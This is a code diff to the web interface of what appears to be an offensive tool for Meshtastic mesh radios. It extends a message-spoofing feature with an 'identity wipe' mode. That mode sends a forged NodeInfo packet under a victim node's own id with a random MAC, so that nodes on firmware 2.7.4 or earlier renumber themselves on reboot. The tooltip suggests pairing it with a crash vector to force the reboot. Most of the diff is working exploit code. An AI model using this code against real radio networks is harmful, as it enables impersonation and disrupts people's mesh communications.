@@ -1324,14 +1324,22 @@ function positionTab() {
 }
 
 // Impersonate — send a TEXT_MESSAGE_APP spoofed as a chosen node on a chosen
-// channel (crafted client-side, TX'd via /api/tx).
-const imp = state({ from: "", to: "", text: "hello mesh", channel: "0x08", key: "AQ==", status: "" });
+// channel (crafted client-side, TX'd via /api/tx). Wipe mode sends a NodeInfo
+// from the victim's OWN id with a foreign macaddr instead (forced-renumber
+// identity wipe, fw <= 2.7.4 — see docs/impersonate.md).
+const imp = state({ from: "", to: "", text: "hello mesh", channel: "0x08", key: "AQ==", wipe: false, status: "" });
 async function sendImpersonate() {
   const from = (parseInt(imp.from, 16) || 0) >>> 0;
   if (!from) { imp.status = "need spoof id (hex) — pick a node"; return; }
-  if (!imp.text) { imp.status = "empty message"; return; }
+  if (!imp.wipe && !imp.text) { imp.status = "empty message"; return; }
   const to = imp.to ? (parseInt(imp.to, 16) >>> 0) : 0xffffffff;
-  const plain = encodeData({ portnum: "TEXT_MESSAGE_APP", payload: imp.text });
+  const plain = imp.wipe
+    ? encodeData({ portnum: "NODEINFO_APP", payload: {
+        id: "!" + from.toString(16).padStart(8, "0"),
+        long_name: "Meshtastic 0000", short_name: "0000",
+        macaddr: btoa(String.fromCharCode(...crypto.getRandomValues(new Uint8Array(6)))),
+        hw_model: "HELTEC_V3" } })
+    : encodeData({ portnum: "TEXT_MESSAGE_APP", payload: imp.text });
   const id = (Math.random() * 0x100000000) >>> 0;
   try {
     const ct = await encrypt(plain, { id, from }, imp.key);
@@ -1362,6 +1370,10 @@ function impersonateTab() {
     row("channel hash (hex)", "channel"),
     row("key (base64)", "key"),
     el("div", { class: "keyrow" }, [el("span", { class: "keylbl" }, "message"), el("input", { class: "keyin", spellcheck: "false", bind: [imp, "text"] })]),
+    el("label", { class: "keyrow", title: "send a NodeInfo AS the victim with a random foreign MAC — on fw <= 2.7.4 the victim's own db takes it, and pickNewNodeNum() renumbers it on next reboot (chain with a crash vector to force the reboot). Fixed in v2.7.5" }, [
+      el("input", { type: "checkbox", bind: [imp, "wipe"] }),
+      el("span", { class: "keylbl" }, "identity wipe (NodeInfo, fw≤2.7.4)"),
+    ]),
     el("button", { class: "btn go", onclick: sendImpersonate }, "send message"),
     el("p", { class: "todo" }, () => imp.status || "—"),
   ]);
